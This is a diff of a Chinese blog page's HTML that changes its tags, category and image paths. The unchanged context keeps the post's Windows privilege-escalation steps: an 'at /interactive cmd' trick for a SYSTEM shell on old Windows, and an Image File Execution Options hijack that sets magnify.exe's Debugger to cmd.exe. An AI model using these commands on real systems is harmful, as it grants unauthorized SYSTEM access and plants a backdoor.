@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="web安全,提权,提权,Windows," />
+    <meta name="keywords" content="提权,提权," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/web%E5%AE%89%E5%85%A8/">
-            web安全
+          <a href="/categories/%E6%8F%90%E6%9D%83/">
+            提权
           </a>
       </span>
     
@@ -254,9 +254,9 @@
       <h3 id="2003，xp，2000-at命令提权"><a href="#2003，xp，2000-at命令提权" class="headerlink" title="2003，xp，2000 at命令提权"></a>2003，xp，2000 at命令提权</h3><p>at 命令是2003 等带的计划任务命令，而且at命令默认是以system权限启动的。可以利用at命令进行提权</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">at 创建一个计划任务,在11:42分钟执行运行一个新的cmd窗口</span><br><span class="line">at 11:42 /interactive cmd </span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/017/image-20220327113809000.png" alt="image-20220327113809000"></p>
+<p><img src="/images/notes/015/image-20220327113809000.png" alt="image-20220327113809000"></p>
 <p>在弹出的cmd窗口中查看当前权限，system权限</p>
-<p><img src="/images/notes/017/image-20220327113809001.png" alt="image-20220327113809001"></p>
+<p><img src="/images/notes/015/image-20220327113809001.png" alt="image-20220327113809001"></p>
 <p>at 其他命令</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br></pre></td><td class="code"><pre><span class="line">AT [\\computername] [ [id] [/DELETE] | /DELETE [/YES]]</span><br><span class="line">AT [\\computername] time [/INTERACTIVE]</span><br><span class="line">    [ /EVERY:date[,...] | /NEXT:date[,...]] &quot;command&quot;</span><br><span class="line"></span><br><span class="line">\\computername       指定远程计算机。如果省略这个参数，</span><br><span class="line">                     会计划在本地计算机上运行命令。</span><br><span class="line">id                   指定给已计划命令的识别号。</span><br><span class="line">/delete              删除某个已计划的命令。如果省略 id，</span><br><span class="line">                     计算机上所有已计划的命令都会被删除。</span><br><span class="line">/yes                 不需要进一步确认时，跟删除所有作业</span><br><span class="line">                     的命令一起使用。</span><br><span class="line">time                 指定运行命令的时间。</span><br><span class="line">/interactive         允许作业在运行时，与当时登录的用户</span><br><span class="line">                     桌面进行交互。</span><br><span class="line">/every:date[,...]    每个月或每个星期在指定的日期运行命</span><br><span class="line">                     令。如果省略日期，则默认为在每月的</span><br><span class="line">                     本日运行。</span><br><span class="line">/next:date[,...]     指定在下一个指定日期(如，下周四)运</span><br><span class="line">                     行命令。如果省略日期，则默认为在每</span><br><span class="line">                     月的本日运行。</span><br><span class="line">&quot;command&quot;            准备运行的 Windows NT 命令或批处理</span><br><span class="line">                     程序。</span><br></pre></td></tr></table></figure>
 
@@ -269,7 +269,7 @@
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Get-Acl -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\&quot; | fl *</span><br></pre></td></tr></table></figure>
 
 <p>如果配置了普通用户具有SetValue,CreateSubKey,ReadKey 等设置，创建，读取权限的话就可以对注册表进行所有操作。</p>
-<p><img src="/images/notes/017/image-20221223215816000.png" alt="image-20221223215816000"></p>
+<p><img src="/images/notes/015/image-20221223215816000.png" alt="image-20221223215816000"></p>
 <p>映像劫持</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">创建一个magnify.exe 系统自带的放大镜映像项，magnify.exe键值加入一个新的串值类型的值项&quot;Debugger&quot;，值为cmd.exe(也可以为绝对路径)</span><br><span class="line"></span><br><span class="line">REG ADD &quot;HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\magnify.exe&quot;  /v Debugger /d &quot;cmd.exe&quot;</span><br></pre></td></tr></table></figure>
 
@@ -316,12 +316,6 @@
           <span class="span--tag">
             <a href="/tags/%E6%8F%90%E6%9D%83/">
               #提权
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/Windows/">
-              #Windows
             </a>
           </span>
           
